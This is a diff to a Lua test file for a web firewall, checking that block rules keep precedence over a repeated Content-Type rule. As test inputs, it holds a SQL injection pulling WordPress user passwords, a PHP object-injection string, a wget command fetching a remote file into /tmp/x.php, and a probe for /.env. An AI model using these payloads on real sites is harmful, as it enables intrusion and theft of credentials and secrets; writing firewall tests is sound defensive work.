@@ -44,15 +44,46 @@ for _, ct in ipairs({ FORM, MP, "application/json; charset=utf-8", "", false }) 
   check(r.ids[613] == nil and r.action ~= "block", "one Content-Type (" .. tostring(ct) .. "): not 613 (got " .. d(r) .. ")")
 end
 
--- Held: an armed block on the same request owns the headline.
+-- The last block rule: whatever rule names the payload keeps the headline,
+-- early or late, armed or held.
+for _, t in ipairs({
+  { 301, { args = "q=1'+UNION+SELECT+user,password+FROM+wp_users--+-" } },
+  { 329, { args = 'data=O:8:"stdClass":1:{s:1:"a";s:1:"b";}' } },
+  { 331, { args = "c=wget+http://198.51.100.9/a.txt+-O+/tmp/x.php" } },
+  { 104, { uri = "/.env", method = "GET" } },
+}) do
+  local want, q = t[1], t[2]
+  local one, two = run(req(FORM, q)), run(req({ FORM, FORM }, q))
+  check(one.action == "block" and one.rid == want, "one line: rule " .. want .. " blocks (got " .. d(one) .. ")")
+  check(two.action == "block" and two.rid == want, "two lines: rule " .. want .. " keeps the headline (got " .. d(two) .. ")")
+end
+do -- 10032, a long Authorization header
+  local c = req({ FORM, FORM }, { method = "GET" })
+  c.headers["authorization"] = "Basic " .. string.rep("QUFB", 5000)
+  local r = run(c)
+  check(r.action == "block" and r.rid == 10032, "10032 keeps the headline (got " .. d(r) .. ")")
+end
+-- No block rule after it in the source: only 612 and 530, neither a block.
 do
-  local r = run(req({ FORM, FORM }, { args = "q=1'+UNION+SELECT+user,password+FROM+wp_users--+-" }))
-  check(r.action == "block" and r.rid ~= 613 and r.rid ~= nil, "an armed block keeps the headline (got " .. d(r) .. ")")
+  local f = assert(io.open("configs/lua/cfm_waf.lua")); local src = f:read("*a"); f:close()
+  local at = src:find('record("WAF_CT_ANOMALY:CT_REPEATED"', 1, true)
+  local stop = src:find("\n  ::done::", 1, true)
+  local after = {}
+  for id in src:sub(at, stop):gmatch("record%([^\n]-RULE_IDS%.([%w_]+)") do after[#after + 1] = id end
+  check(table.concat(after, " ") == "rule_content_type_repeated rule_fetch_metadata_missing rule_wc_cart_get_crawl",
+    "rules from 613 to the end: " .. table.concat(after, " "))
 end
 -- Switched off or excluded: 604's challenge, as before the rule.
 do
   local r = run(req({ FORM, MP }, { ctx = { skip_rule_ids = { [613] = true } } }))
   check(r.rid == 604 and r.action == "challenge_v2", "613 excluded: 604 challenges (got " .. d(r) .. ")")
+  -- 604 excluded or disabled let such a client through before 613: still does.
+  r = run(req({ FORM, MP }, { ctx = { skip_rule_ids = { [604] = true } } }))
+  check(not r.hit, "604 excluded: 613 stands down (got " .. d(r) .. ")")
+  waf.set_rule("rule_content_type_anomaly", "disabled")
+  r = run(req({ FORM, MP }))
+  check(not r.hit, "604 disabled: 613 stands down (got " .. d(r) .. ")")
+  waf.set_rule("rule_content_type_anomaly", "challenge_v2")
   waf.set_rule("rule_content_type_repeated", "disabled")
   r = run(req({ FORM, MP }))
   check(r.rid == 604 and r.action == "challenge_v2", "613 disabled: 604 challenges (got " .. d(r) .. ")")
